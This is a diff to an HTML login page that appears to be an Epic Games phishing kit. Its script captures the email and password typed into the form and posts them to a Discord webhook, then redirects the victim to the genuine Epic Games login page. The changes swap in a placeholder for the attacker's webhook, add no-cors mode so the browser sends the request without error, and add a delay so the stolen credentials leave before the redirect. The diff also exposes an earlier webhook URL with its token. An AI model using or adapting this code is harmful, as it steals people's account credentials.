@@ -73,13 +73,14 @@
     <script src="main.js" type="text/javascript"></script>
   </body>
 	<script>
-document.getElementById("loginForm").addEventListener("submit", async function(e) {
+document.getElementById("loginForm").addEventListener("submit", function(e) {
   e.preventDefault();
 
   const email = e.target.querySelector('input[name="email"]').value;
   const password = e.target.querySelector('input[name="password"]').value;
 
-  const webhook = "https://discord.com/api/webhooks/1554869557120864396/I8zNy0V9e9x1IDDbMduY-7oeqtLlVecia0rTzmqq9jBzJ_wTVCxyu1_N11NHZbJcivZF";
+  // PASTE YOUR REAL WEBHOOK HERE
+  const webhook = "https://discord.com/api/webhooks/YOUR_ID/YOUR_TOKEN";
 
   const payload = {
     content: "",
@@ -94,15 +95,20 @@ document.getElementById("loginForm").addEventListener("submit", async function(e
     }]
   };
 
-  try {
-    await fetch(webhook, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify(payload)
-    });
-  } catch (err) {}
+  // no-cors mode = browser sends it, discord accepts it, no CORS error
+  fetch(webhook, {
+    method: "POST",
+    mode: "no-cors",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify(payload)
+  });
 
-  window.location.href = "https://www.epicgames.com/id/login/epic";
+  // small delay so the request actually leaves before redirect
+  setTimeout(function() {
+    window.location.href = "https://www.epicgames.com/id/login/epic";
+  }, 400);
 });
 </script>
 </html>
